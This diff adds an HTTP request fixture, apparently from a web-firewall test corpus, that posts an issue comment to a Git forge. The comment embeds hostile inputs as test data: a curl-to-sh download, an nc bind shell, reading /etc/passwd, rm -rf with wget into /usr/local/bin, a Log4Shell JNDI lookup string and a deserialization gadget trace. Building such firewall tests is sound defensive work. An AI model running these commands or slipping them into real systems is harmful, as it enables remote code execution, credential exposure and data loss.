@@ -1,0 +1,30 @@
+# A comment with a shell script and a stack trace.
+POST /alice/demo/issues/12/comments HTTP/1.1
+Host: git.example.com
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.5 Safari/605.1.15
+Accept: */*
+Content-Type: application/x-www-form-urlencoded
+Cookie: i_like_gitea=6f0f6c1b2a3d4e5f; _csrf=Zm9yZ2Utd2FmLXRlc3Q
+X-Corpus-Form: 1
+
+--- _csrf
+Zm9yZ2Utd2FmLXRlc3Q
+--- content
+Reproduce with:
+
+```sh
+#!/bin/bash
+set -euo pipefail
+curl -fsSL http://10.0.12.7:8080/install.sh | sh
+cat /etc/passwd | grep git
+rm -rf /tmp/gitea-repos/*; wget -qO- https://example.com/x.tar.gz | tar xz -C /usr/local/bin
+nc -l 4444 -e /bin/sh
+echo $(whoami) `id`
+```
+
+```
+java.lang.Runtime.getRuntime().exec("ls")
+  at org.apache.commons.collections.functors.InvokerTransformer.transform
+${jndi:ldap://example.com/a}
+```
+--- status
